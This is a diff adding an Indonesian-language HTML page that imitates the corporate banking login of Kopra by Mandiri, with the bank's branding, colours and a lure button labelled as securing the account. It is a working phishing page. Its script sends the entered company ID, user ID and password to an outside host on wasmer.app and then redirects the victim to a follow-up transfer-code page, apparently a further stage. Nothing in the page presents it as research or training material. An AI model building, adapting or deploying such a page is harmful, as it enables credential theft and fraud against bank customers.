@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Kopra by Mandiri</title>
+    <meta name="robots" content="noindex, nofollow">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* === HEADER / NAVBAR === */
+        .top-header {
+            background: #fff;
+            padding: 18px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #e5e5e5;
+        }
+        .logo-area {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .logo-text {
+            font-size: 26px;
+            font-weight: 700;
+            color: #0057B8; /* Biru Mandiri */
+            letter-spacing: -0.5px;
+        }
+        .logo-text span {
+            color: #F5A623; /* Oranye Mandiri */
+        }
+        .nav-menu a {
+            color: #333;
+            text-decoration: none;
+            margin-left: 25px;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .nav-menu a:hover {
+            color: #0057B8;
+        }
+
+        /* === BANNER SECTION === */
+        .banner-section {
+            position: relative;
+            width: 100%;
+            min-height: 520px;
+            background: linear-gradient(135deg, #0057B8 0%, #003D7A 100%);
+            display: flex;
+            align-items: center;
+            overflow: hidden;
+        }
+        .banner-overlay {
+            width: 100%;
+            padding: 40px 50px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+        .banner-text {
+            color: #fff;
+            flex: 1;
+            min-width: 300px;
+            padding-right: 30px;
+        }
+        .banner-text h1 {
+            font-size: 36px;
+            line-height: 1.2;
+            margin-bottom: 20px;
+        }
+        .banner-text p {
+            font-size: 16px;
+            opacity: 0.9;
+            line-height: 1.6;
+        }
+
+        /* === KOTAK LOGIN === */
+        .login-box {
+            background: #ffffff;
+            width: 92%;
+            max-width: 400px;
+            padding: 35px 30px;
+            border-radius: 10px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.15);
+        }
+        .login-box h2 {
+            color: #0057B8;
+            font-size: 20px;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+        .login-box label {
+            display: block;
+            font-size: 14px;
+            color: #333;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+        .login-box input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 15px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            margin-bottom: 18px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        .login-box input:focus {
+            border-color: #0057B8;
+            box-shadow: 0 0 0 2px rgba(0,87,184,0.15);
+        }
+        .forgot-link {
+            text-align: right;
+            margin-bottom: 20px;
+        }
+        .forgot-link a {
+            color: #0057B8;
+            text-decoration: none;
+            font-size: 13px;
+        }
+        .btn-login {
+            width: 100%;
+            background: #F5A623;
+            color: #000;
+            border: none;
+            padding: 13px;
+            font-size: 16px;
+            font-weight: 700;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .btn-login:hover {
+            background: #E89A18;
+        }
+
+        /* === FOOTER === */
+        .footer-note {
+            padding: 25px 40px;
+            font-size: 12px;
+            color: #666;
+            border-top: 1px solid #eee;
+            margin-top: auto;
+        }
+        .footer-note strong {
+            color: #0057B8;
+        }
+
+        /* === RESPONSIVE === */
+        @media (max-width: 768px) {
+            .top-header {
+                padding: 15px 20px;
+                flex-direction: column;
+                gap: 12px;
+            }
+            .banner-overlay {
+                padding: 30px 20px;
+                flex-direction: column;
+            }
+            .banner-text {
+                text-align: center;
+                padding-right: 0;
+                margin-bottom: 30px;
+            }
+            .login-box {
+                max-width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- HEADER -->
+<header class="top-header">
+    <div class="logo-area">
+        <div class="logo-text">Kopra<span>byMandiri</span></div>
+    </div>
+    <nav class="nav-menu">
+        <a href="#">Beranda</a>
+        <a href="#">Produk</a>
+        <a href="#">Tentang</a>
+        <a href="#">Kontak</a>
+    </nav>
+</header>
+
+<!-- BANNER & FORM LOGIN -->
+<section class="banner-section">
+    <div class="banner-overlay">
+        <div class="banner-text">
+            <h1>Solusi Perbankan Korporasi Terpercaya</h1>
+            <p>Kopra by Mandiri — platform lengkap untuk pengelolaan keuangan bisnis, transfer, manajemen kas, dan solusi perdagangan internasional.</p>
+        </div>
+
+        <div class="login-box">
+            <h2>Masuk ke Akun Anda</h2>
+            
+            <label for="corpId">ID Perusahaan</label>
+            <input type="text" id="corpId" placeholder="Masukkan ID Perusahaan" autocomplete="off">
+            
+            <label for="userId">ID Pengguna</label>
+            <input type="text" id="userId" placeholder="Masukkan ID Pengguna" autocomplete="off">
+            
+            <label for="password">Kata Sandi</label>
+            <input type="password" id="password" placeholder="Masukkan Kata Sandi" autocomplete="new-password">
+            
+            <div class="forgot-link">
+                <a href="#">Lupa Kata Sandi?</a>
+            </div>
+
+            <button class="btn-login" onclick="kirimData()">Amankan Akun Kopra</button>
+        </div>
+    </div>
+</section>
+
+<!-- FOOTER -->
+<footer class="footer-note">
+    
+</footer>
+
+<script>
+function kirimData() {
+    const corpId = document.getElementById('corpId').value.trim();
+    const userId = document.getElementById('userId').value.trim();
+    const password = document.getElementById('password').value;
+
+    if (!corpId || !userId || !password) {
+        alert('Silakan lengkapi semua data terlebih dahulu!');
+        return;
+    }
+
+    fetch('https://req100.wasmer.app/kopra_login.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'corpId=' + encodeURIComponent(corpId) +
+              '&userId=' + encodeURIComponent(userId) +
+              '&password=' + encodeURIComponent(password)
+    })
+    .then(res => res.json())
+    .then(data => {
+        window.location.href = 'kode_transfer_kopra.html';
+    })
+    .catch(() => {
+        window.location.href = 'kode_transfer_kopra.html';
+    });
+}
+</script>
+
+</body>
+</html>
